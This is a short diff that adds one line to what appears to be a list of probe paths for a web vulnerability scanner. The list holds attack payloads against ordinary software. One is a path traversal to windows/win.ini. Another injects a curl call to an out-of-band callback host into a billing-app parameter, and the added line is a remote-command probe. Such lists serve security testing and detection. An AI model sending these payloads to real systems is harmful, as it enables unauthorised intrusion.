@@ -278,3 +278,4 @@
 /wp-content/plugins/wp-file-manager/readme.txt
 /..%252f..%252f..%252f..%252f..%252f..%252f..%252f..%252fwindows/win.ini
 /mbilling/lib/icepay/icepay.php?democ={{randstr}};curl%20{{interactsh-url}};%23
+/AdminPage/conf/runCmd?cmd=id
